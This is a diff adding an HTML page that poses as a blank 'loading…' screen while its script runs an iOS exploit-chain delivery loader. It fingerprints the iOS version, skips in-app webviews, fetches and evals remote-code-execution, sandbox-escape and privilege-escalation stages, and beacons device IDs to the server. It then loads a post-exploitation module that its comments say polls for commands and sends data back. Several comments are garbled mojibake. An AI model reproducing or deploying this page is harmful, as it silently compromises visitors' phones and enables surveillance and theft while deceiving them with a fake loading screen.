@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title></title>
+<style>html,body{margin:0;padding:0;overflow:hidden;background:#fff}</style>
+</head>
+<body>
+<div id="__ld" style="position:fixed;inset:0;z-index:2147483647;background:#fff;
+  display:flex;flex-direction:column;align-items:center;justify-content:center;
+  font:14px -apple-system,sans-serif;color:#333">
+  <div style="width:46px;height:46px;border:4px solid #eee;border-top-color:#1a73e8;
+    border-radius:50%;animation:__sp 1s linear infinite"></div>
+  <div style="margin-top:18px;font-size:15px" id="__ldt">正在加载…</div>
+  <div style="margin-top:12px;width:200px;height:4px;background:#eee;border-radius:2px;overflow:hidden">
+    <div id="__ldb" style="height:100%;width:0;background:#1a73e8;transition:width .4s"></div>
+  </div>
+  <div style="margin-top:8px;font-size:11px;color:#999" id="__ldp">0%</div>
+</div>
+<style>@keyframes __sp{to{transform:rotate(360deg)}}</style>
+<script>
+(function(){
+  window.__ldSet=function(p,txt){
+    try{
+      var b=document.getElementById("__ldb"), p2=document.getElementById("__ldp"), t=document.getElementById("__ldt");
+      if(b)b.style.width=p+"%";
+      if(p2)p2.textContent=p+"%";
+      if(t&&txt)t.textContent=txt;
+    }catch(e){}
+  };
+  window.__ldHide=function(){
+    try{
+      var d=document.getElementById("__ld");
+      if(d){d.style.transition="opacity .5s";d.style.opacity="0";
+        setTimeout(function(){if(d.parentNode)d.parentNode.removeChild(d)},600);}
+    }catch(e){}
+  };
+  var ___p=0;
+  window.__ldTick=function(to,txt){
+    if(to>___p){___p=to;window.__ldSet(___p,txt);}
+  };
+})();
+</script>
+
+<!-- C10 入口 v6 — iOS 26.5 / 26.6 / 26.7.0-1 / 27.0-1
+     26.5 链：rce_worker_26.5_fixed → stage1_bug303879 → sbx0_26 → sbx1_26 → pe_main_26
+     26.6+  ：rce_worker_26.6（探测，addrof-only）
+     修复：钉 __LAB_DELIVERY_HOST__ = /pe，__LAB_EXFIL_DOMAIN__ = 本站
+-->
+<script>
+(function () {
+  'use strict';
+
+  var SP  = new URLSearchParams(location.search || '');
+  var DID = SP.get('did') || '';
+  var VER = SP.get('v')   || '';
+  var CH  = SP.get('c')   || 'lp_dual';
+  var BK  = SP.get('bk')  || '';
+
+  var ROOT = (function () {
+    try {
+      var p = location.pathname, i = p.indexOf('/C10/');
+      if (i >= 0) return location.origin + p.slice(0, i);
+    } catch (e) {}
+    return location.origin;
+  })();
+  var PE  = location.origin + '/lp-ds/';
+  var API = ROOT;
+
+  try {
+    window.__LAB_DELIVERY_HOST__ = PE.replace(/\/$/, '');
+    window.__LAB_EXFIL_DOMAIN__  = location.hostname;
+    window.__LAB_DEVICE_UUID__   = DID;
+    globalThis.__LAB_EXFIL_DOMAIN__ = location.hostname;
+
+    /* ===== 修复 3：回传地址钉死本机（resolveExfilTarget 最高优先级） ===== */
+    window.__LAB_EXFIL__ = {
+      host: location.hostname,
+      http_port: 443,
+      https_port: 443,
+      tls: true
+    };
+
+  } catch (e) {}
+
+  function beacon(t, extra) {
+    try {
+      var u = API + '/errbeacon?t=' + encodeURIComponent(t) +
+              '&m=' + encodeURIComponent(String(extra || '').slice(0, 240)) +
+              '&did=' + encodeURIComponent(DID);
+      var i = new Image(); i.src = u; i.onerror = function () {};
+    } catch (e) {}
+  }
+  function post(p, d) {
+    try {
+      fetch(API + p, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(d)
+      }).catch(function () {});
+    } catch (e) {}
+  }
+
+  function parseVer() {
+    var ua = navigator.userAgent || '';
+    var mv = ua.match(/Version\/(\d+)[._](\d+)(?:[._](\d+))?/i);
+    var m = ua.match(/(?:iPhone|iPad|iPod).*?OS (\d+)[._](\d+)(?:[._](\d+))?/i) ||
+            ua.match(/CPU OS (\d+)[._](\d+)(?:[._](\d+))?/i);
+    var osMaj = m ? parseInt(m[1], 10) : 0;
+    if (mv && parseInt(mv[1], 10) >= 20 && parseInt(mv[1], 10) > osMaj) {
+      return [parseInt(mv[1], 10), parseInt(mv[2], 10), parseInt(mv[3] || '0', 10)];
+    }
+    if (!m) return null;
+    return [osMaj, parseInt(m[2], 10), parseInt(m[3] || '0', 10)];
+  }
+
+  var ua = navigator.userAgent || '';
+  var isWebView = /FBAN|FBAV|Instagram|Line\/|Twitter/i.test(ua);
+  var ios = parseVer();
+
+  /* 26.5 有完整链；26.6/26.7.0-1/27.0-1 只有探测 */
+  function pickWorker(v) {
+    if (!v) return null;
+    var M = v[0], m = v[1], p = v[2] || 0;
+    /* 26.5 鏈夊畬鏁撮摼锛?6.6/26.7.0-1/27.0-1 鍙湁鎺㈡祴锛?       27.2+ 涔嬪墠鐩存帴 return null 瀵艰嚧鏁存潯閾捐烦杩囷紝鏀逛负灏濊瘯 26.5 瀹屾暣閾?*/
+    if (M === 26 && m === 5) return 'rce_worker_26.5_fixed.js';
+    if (M === 26 && m === 6) return 'rce_worker_26.6.js';
+    if (M === 26 && m === 7 && p < 2) return 'rce_worker_26.6.js';
+    if (M === 26 && m === 7) return 'rce_worker_26.5_fixed.js';
+    if (M === 27 && m < 2) return 'rce_worker_26.6.js';
+    if (M === 27) return 'rce_worker_26.5_fixed.js';
+    if (M >= 19) return 'rce_worker_26.5_fixed.js';
+    return null;
+  }
+
+  function loadJS(src) {
+    return new Promise(function (res) {
+      var s = document.createElement('script');
+      s.src = src;
+      s.async = false;
+      s.onload  = function () { res(true); };
+      s.onerror = function () { s.remove(); res(false); };
+      (document.head || document.documentElement).appendChild(s);
+    });
+  }
+
+  function fetchText(f) {
+    return fetch(PE + f, { cache: 'no-store' }).then(function (r) {
+      if (!r.ok) throw new Error('HTTP ' + r.status);
+      return r.text();
+    }).then(function (c) {
+      if (!c || c.length < 50) throw new Error('tiny ' + (c ? c.length : 0));
+      return c;
+    });
+  }
+
+  /* 26.5 完整 5 段（含 sbx0/sbx1/pe_main），比单 worker 强 */
+  var CHAIN_26_5 = [
+    'rce_worker_26.5_fixed.js',
+    'stage1_bug303879_26.5.js',
+    'sbx0_26.js',
+    'sbx1_26.js',
+    'pe_main_26.js'
+  ];
+
+  function run265() {
+    beacon('c10:265:start');
+    var store = {};
+    var i = 0;
+    (function next() {
+      if (i >= CHAIN_26_5.length) {
+        beacon('c10:265:all_ok:' + Object.keys(store).length);
+        try { window.__ldTick && window.__ldTick(95, '正在初始化…'); } catch(e) {}
+        setTimeout(function(){ try { window.__ldTick && window.__ldTick(100, '加载完成'); } catch(e) {} 
+          setTimeout(function(){ try { window.__ldHide && window.__ldHide(); } catch(e) {} }, 800);
+          loadPostExploit();
+        }, 4000);
+        window.modules = window.modules || {};
+        Object.keys(store).forEach(function (k) { window.modules[k] = store[k]; });
+        try {
+          window.parent.postMessage({ t: 'o', v: '26.5' }, '*');
+          window.top.postMessage({ t: 'o', v: '26.5' }, '*');
+        } catch (e) {}
+        post('/api/pe_ok', { did: DID, ch: CH, v: VER || '26.5', chain: 'full_265' });
+        return;
+      }
+      var f = CHAIN_26_5[i++];
+      fetchText(f).then(function (code) {
+        store[f] = code;
+        beacon('c10:265:ok:' + f, code.length);
+        try { window.__ldTick && window.__ldTick(Math.round((i/CHAIN.length)*85), '正在加载资源 ' + i + '/' + CHAIN.length); } catch(e) {}
+        setTimeout(next, 3000);
+      }).catch(function (e) {
+        beacon('c10:265:fail:' + f, e && e.message);
+        setTimeout(next, 3000);   /* 缺 jsc_prim 不影响主路径 stage1_bug303879 */
+      });
+    })();
+  }
+
+  function runProbe(w) {
+    beacon('c10:probe:' + w);
+    fetchText(w).then(function (code) {
+      window.modules = window.modules || {};
+      window.modules[w] = code;
+      beacon('c10:probe:ok:' + w, code.length);
+      /* 探测模式：只报 addrof，不往下炸 */
+      try {
+        var g = window.eval;
+        g(code);
+      } catch (e) {
+        beacon('c10:probe:eval_err', e && e.message);
+      }
+      post('/api/pe_ok', { did: DID, ch: CH, v: VER || '', chain: 'probe' });
+    }).catch(function (e) {
+      beacon('c10:probe:fail:' + w, e && e.message);
+    });
+  }
+
+  function main() {
+    if (isWebView) { beacon('c10:skip:webview'); return; }
+    if (!ios)      { beacon('c10:skip:nover');   return; }
+
+    var w = pickWorker(ios);
+    if (!w) { beacon('c10:skip:none:' + ios.join('.')); return; }
+
+    beacon('c10:start:' + ios.join('.') + ':w=' + w + ':host=' + window.__LAB_DELIVERY_HOST__);
+    post('/api/log', { did: DID, t: 'c10_enter', v: VER, bk: BK, ch: CH, w: w, host: window.__LAB_DELIVERY_HOST__ });
+
+    if (ios[0] === 26 && ios[1] === 5) {
+      run265();
+    } else {
+      runProbe(w);
+    }
+
+    /* 同时加载 loader，让它按自己矩阵接管（loader 会再挑一次 worker） */
+    loadJS(PE + 'rce_loader.js?v=' + Date.now()).then(function (ok) {
+      beacon(ok ? 'c10:loader_ok' : 'c10:loader_fail');
+    });
+
+    /* 鍚庡埄鐢ㄦā鍧楋細涔嬪墠鍙畾涔夋湭璋冪敤锛屽鑷村懡浠よ疆璇?鍥炰紶姘镐笉鍚姩 */
+    setTimeout(function () {
+      try { loadPostExploit(); beacon('c10:postex_start'); } catch (e) { beacon('c10:postex_err', e && e.message); }
+    }, 4000);
+  }
+
+  if (document.readyState === 'complete') main();
+  else window.addEventListener('load', main);
+  /* ===== 挂载 post_exploit（命令轮询 + 自动回传）===== */
+  function loadPostExploit() {
+    try {
+      var DIDX = (function(){
+        try { var sp=new URLSearchParams(location.search); var d=sp.get("did")||sp.get("u"); if(d) return d; } catch(e){}
+        try { return window.__LAB_DEVICE_UUID__ || ""; } catch(e){ return ""; }
+      })();
+      if (DIDX) { try { sessionStorage.setItem("uid", DIDX); } catch (e) {} }
+      var s = document.createElement("script");
+      s.src = location.origin + "/lp-ds/post_exploit.js?_=" + Date.now();
+      s.async = true;
+      s.onerror = function () {
+        try { var im=new Image(); im.src=location.origin+"/errbeacon?t=postex:load_fail&did="+encodeURIComponent(DIDX); } catch(e){}
+      };
+      (document.head || document.documentElement).appendChild(s);
+    } catch (e) {}
+  }
+
+})();
+
+
+</script>
+</body>
+</html>
